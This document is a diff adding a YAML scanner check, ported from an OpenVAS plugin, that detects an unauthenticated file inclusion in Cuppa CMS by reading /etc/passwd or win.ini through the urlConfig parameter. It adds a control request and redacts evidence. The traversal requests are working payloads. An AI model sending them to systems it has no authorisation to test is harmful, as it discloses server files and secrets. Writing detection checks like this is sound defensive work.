@@ -1,0 +1,215 @@
+# Cuppa CMS alertConfigField.php urlConfig file inclusion
+#
+# Cuppa CMS beta 0.1 (alerts/alertConfigField.php) includes the unauthenticated "urlConfig" query parameter without
+# validation, so "../" sequences read any file the web server user can read.
+#
+# Detection (benign, read-only): for the web root and /cuppa and /cms, fetch index.php and require the Cuppa CMS
+# login page (">Cuppa CMS" and "Username<"); then GET alerts/alertConfigField.php?urlConfig=<15 x ../>etc/passwd
+# and match the CONTENT of /etc/passwd; when the page answers but no passwd line comes back,
+# windows/win.ini. QoD 75 (response analysis). Nothing is written.
+#
+# Improvements over the source NASL:
+#   - The NASL matches the file name anywhere in the reply; the feed reads the file content with a strict line
+#     pattern.
+#   - A control request (same parameter, an absent random directory that still ends with the file that hit) must
+#     come back WITHOUT the file, so a blanket responder or a honeypot keying a fake file on the path suffix is
+#     not reported (fail-closed: no control reply -> no finding).
+#   - The account name (unless "root"), password field and gecos of the uid-0 line are redacted before they
+#     reach the finding.
+#
+# No CVE applies, so no cvss.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_cuppa_cms_file_inclusion_vuln.nasl (GPL-2.0-only).
+uid: 9eb6ed16-cc5b-457c-9313-2d13affa0df1
+name: "Cuppa CMS alertConfigField.php urlConfig file inclusion"
+description: |
+  Tests Cuppa CMS (beta 0.1) for the unauthenticated file inclusion in alerts/alertConfigField.php, which reads
+  the file named by the urlConfig query parameter. In the web root, /cuppa and /cms the feed first requires the
+  Cuppa CMS login page, then requests the script with urlConfig set to fifteen "../" sequences followed by
+  etc/passwd and, when no passwd content comes back, windows/win.ini. The content of the file in the reply
+  confirms the flaw. A control request for an absent random path through the same parameter must not return the
+  file, so a server that serves the same content on every request is not reported. Only world-readable system
+  files are read. The account name (unless root), password field and gecos of the uid-0 line are redacted from
+  the evidence.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [cuppa-cms, php, file-inclusion, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "http://www.cuppacms.com/"
+  # OpenVAS/Greenbone NASL 2013/gb_cuppa_cms_file_inclusion_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/cuppa", "/cms"]
+
+  - id: init-index
+    action: set_var
+    var_name: idx
+    var_value: {status: 0, body: ""}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-path
+    action: set_var
+    var_name: ctrl_path
+    var_value: ""
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: index-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: idx
+
+  - id: cuppa-gate
+    action: script
+    store_as: cuppa
+    code: |
+      type_of(idx.body) == "string" && idx.body.contains(">Cuppa CMS") && idx.body.contains("Username<")
+
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/alerts/alertConfigField.php?urlConfig=../../../../../../../../../../../../../../../etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "cuppa == true"
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        let name = passwd_m.captures[0];
+        name.trim();
+        if name == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{dir}}/alerts/alertConfigField.php?urlConfig=../../../../../../../../../../../../../../../windows/win.ini"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  # Control: absent random directory, but the path still ENDS with the file that hit.
+  - id: control-path
+    action: script
+    code: |
+      let f = if lin_proof != "" { "etc/passwd" } else { win_file };
+      "noctis-absent-" + oob_token + "/" + f
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_path
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/alerts/alertConfigField.php?urlConfig=../../../../../../../../../../../../../../../{{ctrl_path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != "" || win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Cuppa CMS alertConfigField.php urlConfig file inclusion"
+        description: "An unauthenticated GET to the Cuppa CMS alerts/alertConfigField.php with the urlConfig parameter set to /etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw discloses any other file the web server user can read, such as the CMS configuration file."
+        remediation: "Remove or update Cuppa CMS, or make alertConfigField.php validate the urlConfig parameter, and restrict the administration area to trusted networks."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET {{dir}}/alerts/alertConfigField.php?urlConfig=../../../../../../../../../../../../../../../etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-windows
+    action: match
+    source: win_file
+    pattern: "^windows/win\\.ini$"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Cuppa CMS alertConfigField.php urlConfig file inclusion"
+        description: "An unauthenticated GET to the Cuppa CMS alerts/alertConfigField.php with the urlConfig parameter set to /windows/win.ini returned that file's content, while the same request for an absent file did not. The same flaw discloses any other file the web server user can read, such as the CMS configuration file."
+        remediation: "Remove or update Cuppa CMS, or make alertConfigField.php validate the urlConfig parameter, and restrict the administration area to trusted networks."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET {{dir}}/alerts/alertConfigField.php?urlConfig=../../../../../../../../../../../../../../../windows/win.ini returned the content of windows/win.ini; control for an absent file returned no file content"
+      stop: true
